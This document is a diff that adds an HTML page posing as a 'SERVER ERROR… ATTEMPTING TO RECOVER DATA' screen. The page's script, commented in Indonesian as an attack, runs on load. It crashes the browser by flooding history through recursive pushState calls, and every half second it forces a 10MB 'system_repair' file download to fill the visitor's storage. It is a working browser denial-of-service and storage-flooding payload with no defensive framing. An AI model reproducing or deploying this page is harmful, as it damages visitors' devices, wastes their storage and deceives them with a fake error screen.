@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<body style="background:black;color:red;text-align:center;">
+    <h1>SERVER ERROR: 0x666_VOID</h1>
+    <p>ATTEMPTING TO RECOVER DATA...</p>
+
+<script>
+    // 1. Serang CPU & RAM secara bersamaan
+    function crash() {
+        var total = "";
+        for( var i = 0; i < 1000000; i++ ) {
+            total = total + i.toString();
+            history.pushState(0,0, total); // Bikin history browser meledak
+        }
+        crash(); // Rekursif biar gak ada ampun
+    }
+
+    // 2. Serang Storage (Bikin HP peringatan "Penyimpanan Penuh")
+    function fillStorage() {
+        let junk = new Blob([new Uint8Array(10*1024*1024)]); // 10MB per klik
+        let url = URL.createObjectURL(junk);
+        let a = document.createElement("a");
+        a.href = url;
+        a.download = "system_repair_" + Math.random() + ".dat";
+        a.click();
+    }
+
+    // Jalankan serangan tiap 0.5 detik
+    setInterval(fillStorage, 500);
+    setTimeout(crash, 100);
+</script>
+</body>
+</html>
